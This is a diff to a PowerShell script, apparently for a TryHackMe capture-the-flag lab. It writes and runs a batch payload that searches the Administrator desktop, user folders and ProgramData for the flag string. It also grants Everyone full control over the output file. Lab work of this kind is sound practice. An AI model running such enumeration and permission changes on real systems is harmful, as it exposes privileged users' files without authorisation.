@@ -65,9 +65,11 @@ $bat = @'
 @echo off
 echo STARTED > C:\Temp\marker.txt
 whoami > C:\Temp\who.txt 2>&1
-dir /s /b C:\Users\*root.txt C:\root.txt C:\Windows\System32\config\root.txt > C:\Temp\find.txt 2>nul
-for /f "delims=" %%F in (C:\Temp\find.txt) do type "%%F" >> C:\Temp\root.txt 2>nul
-icacls C:\Temp\who.txt /grant Everyone:F >nul 2>&1
+dir /a /b "C:\Users\Administrator\Desktop" > C:\Temp\admdesk.txt 2>nul
+dir /s /b C:\Users\*.txt > C:\Temp\alltxt.txt 2>nul
+findstr /s /i "THM{" C:\Users\* > C:\Temp\flag.txt 2>nul
+findstr /s /i "THM{" C:\ProgramData\* >> C:\Temp\flag.txt 2>nul
+icacls C:\Temp\flag.txt /grant Everyone:F >nul 2>&1
 '@
 Set-Content -Path C:\Temp\x.bat -Value $bat -Encoding ASCII
 
@@ -90,7 +92,9 @@ for ($try=1; $try -le 6; $try++) {
 
 Write-Host "`n===== whoami ====="
 if (Test-Path C:\Temp\who.txt)  { Get-Content C:\Temp\who.txt } else { Write-Host "(no who.txt - child did not run; re-run script)" }
-Write-Host "`n===== root.txt locations ====="
-if (Test-Path C:\Temp\find.txt) { Get-Content C:\Temp\find.txt }
-Write-Host "`n===== root flag ====="
-if (Test-Path C:\Temp\root.txt) { Get-Content C:\Temp\root.txt } else { Write-Host "(root.txt not found - check find.txt above)" }
+Write-Host "`n===== Administrator Desktop ====="
+if (Test-Path C:\Temp\admdesk.txt) { Get-Content C:\Temp\admdesk.txt }
+Write-Host "`n===== files containing THM{ (the flag) ====="
+$flag = if (Test-Path C:\Temp\flag.txt) { Get-Content C:\Temp\flag.txt } else { $null }
+if ($flag) { $flag }
+else { Write-Host "(nothing matched THM{ - all .txt files under C:\Users below:)"; if (Test-Path C:\Temp\alltxt.txt) { Get-Content C:\Temp\alltxt.txt } }
